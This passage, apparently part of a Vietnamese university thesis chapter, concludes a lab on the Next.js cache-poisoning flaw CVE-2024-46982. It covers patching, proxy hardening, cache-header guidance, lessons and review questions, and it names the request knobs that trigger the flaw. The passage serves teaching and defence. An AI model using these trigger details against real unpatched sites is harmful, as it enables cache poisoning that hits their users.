+Bản vá gốc là nâng cấp Next.js lên phiên bản đã vá. Điều này trực tiếp vì đây là khuyến nghị của chính nhà cung cấp: advisory xác định 13.5.7 và 14.2.10 là các phiên bản đã vá và nêu rằng không có workaround chính thức hay được khuyến nghị. Trong chương này, khuyến nghị đó trở thành regression oracle cụ thể: nếu cùng các request chế tạo không còn tạo việc đổi phân loại và nạn nhân đến sau không nhận representation đã bị đầu độc, việc nâng cấp đã loại bỏ hành vi có lỗ hổng trong điều kiện được pin của lab. \cite{nextjs-ghsa-gp8f-8m3g-qvj9}
+
+\subsection{Phòng thủ theo chiều sâu tại proxy}
+
+Vì điều kiện trigger trong bài viết công khai phụ thuộc vào các request knob có vẻ nội bộ như \texttt{x-now-route-matches}, reverse proxy tự host có thể giảm bề mặt tấn công bằng cách từ chối chuyển tiếp các header như vậy từ client không tin cậy. Tương tự, nếu route hợp lệ không bao giờ cần data-request parameter từ direct traffic, proxy có thể từ chối chúng. Các biện pháp này đáng dùng, nhưng chương cố ý gọi chúng là \emph{phòng thủ theo chiều sâu} thay vì \emph{bản vá}. Lý do vừa mang tính phương pháp vừa kỹ thuật: nếu một chương luận văn gọi proxy rule là bản vá, điều đó mâu thuẫn với advisory của nhà cung cấp và làm việc tái lập phụ thuộc vào bộ lọc cục bộ thay vì phiên bản framework. \cite{nextjs-ghsa-gp8f-8m3g-qvj9,allam-stale-elixir-2025}
+
+\subsection{Hướng dẫn về Cache-Control}
+
+Bài học vận hành từ tài liệu chính thức là nội dung động và nội dung cacheable phải được giữ khác biệt về hành vi. ISR phải trả ngữ nghĩa shared cache; trang động dành riêng cho người dùng phải trả \texttt{private, no-cache, no-store, max-age=0, must-revalidate}. Mọi quan sát cho thấy SSR route có thể bị ép từ hành vi thứ hai sang hành vi thứ nhất phải được xem là lỗi an toàn ứng dụng, không chỉ là bất thường hiệu năng. \cite{nextjs-self-hosting}
+
+Vì vậy, các dynamic route của lab cố ý chứa giá trị suy ra từ request như \texttt{marker} và \texttt{renderId}. Các field này giúp sinh viên thấy rõ vì sao \texttt{no-store} quan trọng: khi ngữ cảnh request động rò rỉ vào representation dùng chung, khả dụng bị ảnh hưởng trước; bí mật hoặc toàn vẹn có thể bị ảnh hưởng tiếp nếu ứng dụng phản chiếu dữ liệu do attacker kiểm soát. \cite{allam-stale-elixir-2025,nextjs-self-hosting}
+
+\subsection{Hướng dẫn về Fetch Metadata}
+
+Có thể thêm Fetch Metadata gate theo từng route vào profile hardened như một \emph{lựa chọn thiết kế lab}. Mục tiêu của gate này không phải sửa phân loại route của framework mà là giảm các mẫu truy cập cross-site hoặc bằng script bất ngờ đến những trang chỉ nên được truy cập qua luồng điều hướng mong đợi. Trong chương này, gate được phân loại rõ là phòng thủ theo chiều sâu tùy chọn. Nó không thay thế việc nâng cấp và phải được xác thực bằng compatibility test vì chính sách request-context quá chặt có thể làm hỏng luồng điều hướng hoặc nhúng hợp lệ.
+
+\subsection{Các kết luận không an toàn cần tránh}
+
+Các kết luận sau là sai về mặt phương pháp trong lab này:
+
+\begin{itemize}[leftmargin=1.5em]
+  \item ``Lỗi đã được vá vì proxy lọc header.''
+  Kết luận này bỏ qua thí nghiệm cốt lõi và không chứng minh framework đã hết lỗ hổng.
+  \item ``Lỗi này luôn gây stored XSS.''
+  Bài viết gốc nêu rõ stored XSS phụ thuộc việc dữ liệu request được phản chiếu vào SSR response. \cite{allam-stale-elixir-2025}
+  \item ``Mọi cache poisoning ở đây đều phải xuất phát từ Nginx.''
+  Bài viết gốc nói rõ cache trọng yếu trong phần CVE là cache nội bộ của framework. \cite{allam-stale-elixir-2025}
+\end{itemize}
+
+\section{Bài học thực hành và câu hỏi ôn tập}
+
+\subsection{Bài học thực hành}
+
+Bài học thứ nhất là các control knob nội bộ của framework trở thành một phần bề mặt tấn công ngay khi chúng có thể được chạm đến từ traffic thông thường. Lỗ hổng ở đây không phải lỗi tinh chỉnh CDN chung chung; đó là trường hợp input được chế tạo có thể vượt qua ranh giới cấp framework giữa SSR và cacheable rendering. Tóm tắt của PortSwigger nhấn mạnh tầm quan trọng của nhận định này khi xếp nghiên cứu vào top mười kỹ thuật của năm thay vì coi đó là khiếm khuyết triển khai nhỏ. \cite{portswigger-top10-2025}
+
+Bài học thứ hai là \texttt{Cache-Control} vừa là tín hiệu an toàn vừa là tín hiệu hiệu năng. Sinh viên thường học caching qua ví dụ về tốc độ và khả năng mở rộng, nhưng lab này cho thấy chính sách cache sai trên route sai có thể trở thành lỗi ranh giới an toàn giữa các người dùng. Vì vậy tài liệu framework không chỉ là tham chiếu vận hành; nó là một phần của mô hình đe dọa vì xác định điều gì là ``bình thường'' với dynamic route và ISR route. \cite{nextjs-self-hosting}
+
+Bài học thứ ba thuộc về phương pháp. Tái lập lỗi an toàn đòi hỏi cô lập cơ chế thiết yếu trước khi thêm các tầng hạ tầng giống thực tế. Trong lab này, tắt proxy caching ở profile cốt lõi không phải đơn giản hóa làm giảm tính thực tế; đó là điều làm thí nghiệm có thể diễn giải được. Chỉ sau khi phát lại nội bộ framework đã được chứng minh mới nên đưa edge-cache profile tùy chọn vào.
+
+Bài học thứ tư là vá lỗi và hardening là hai hoạt động khác nhau. Sinh viên cần rời lab với hiểu biết vì sao phiên bản Next.js đã vá là bản vá gốc, vì sao lọc ở proxy vẫn hữu ích và vì sao hai nhận định này không mâu thuẫn.
+
+\subsection{Mục tiêu học tập}
+
+Sau khi hoàn thành lab, sinh viên có thể:
+
+\begin{itemize}[leftmargin=1.5em]
+  \item phân biệt hành vi SSR, ISR và App Router qua các header \texttt{Cache-Control} quan sát được;
+  \item giải thích vì sao Pages Router SSR route không động là điều kiện tiên quyết then chốt trong advisory;
+  \item mô tả lỗ hổng như khoảng hở logic khi phân loại route thay vì chỉ là ``cache tệ'';
+  \item tái lập hiệu ứng phát lại đã đầu độc bằng công cụ HTTP thô;
+  \item giải thích vì sao stored XSS trong chuỗi này phụ thuộc việc ứng dụng phản chiếu dữ liệu;
+  \item tách bản vá gốc khỏi phòng thủ theo chiều sâu trong triển khai tự host.
+\end{itemize}
+
+\subsection{Câu hỏi ôn tập}
+
+\begin{enumerate}[leftmargin=2.0em]
+  \item Hãy diễn đạt bằng lời của bạn: bất biến nào phải đúng với Pages Router SSR route không động và request có lỗ hổng vi phạm bất biến đó ra sao?
+  \item Vì sao profile cốt lõi của lab tắt proxy caching, và sự mơ hồ nào sẽ xuất hiện nếu cache reverse proxy được bật ngay từ đầu?
+  \item \texttt{x-now-route-matches} và \texttt{\_\_nextDataReq=1} giữ các vai trò riêng nào trong chuỗi khai thác gốc?
+  \item Vì sao App Router là đối chứng âm trong lab này và vì sao \texttt{pages/blog/[slug].tsx} cũng là đối chứng âm hữu ích?
+  \item Với điều kiện bổ sung nào việc phát lại đã đầu độc kiểu DoS có thể thành stored XSS, và vì sao CVE đơn lẻ không bảo đảm điều đó?
+  \item Vì sao nâng cấp lên 14.2.10 được gọi là bản vá gốc, còn lọc ở proxy và chặn request được gọi là phòng thủ theo chiều sâu?
+  \item So sánh chính sách cache của \texttt{/dashboard} và \texttt{/isr-control}. Route nào phải shared-cacheable, và vì sao?
+  \item Nếu CP2 thất bại trên profile có lỗ hổng, bằng chứng nào bạn sẽ kiểm tra trước để quyết định lỗi nằm ở hình dạng route, hành vi gateway hay version pinning?
+\end{enumerate}
+
+\subsection{Kết luận chương}
+
+CVE-2024-46982 nên được hiểu là lỗi phân loại cache ở mức framework, có thể bị kích hoạt bằng HTTP input được chế tạo rồi khuếch đại bởi nhầm lẫn dạng response. Ý nghĩa an toàn của nó không chỉ nằm ở advisory mà còn ở bài học kỹ thuật: phân loại route, representation của response và chính sách cache cùng tạo thành một ranh giới an toàn. Lab trong chương làm ranh giới này có thể quan sát qua bốn checkpoint và so sánh rõ ràng giữa phiên bản có lỗ hổng với phiên bản đã vá, đồng thời giữ các giả định minh bạch và ưu tiên phòng thủ đúng mức. \cite{portswigger-top10-2025,allam-stale-elixir-2025,nextjs-ghsa-gp8f-8m3g-qvj9,nextjs-self-hosting}
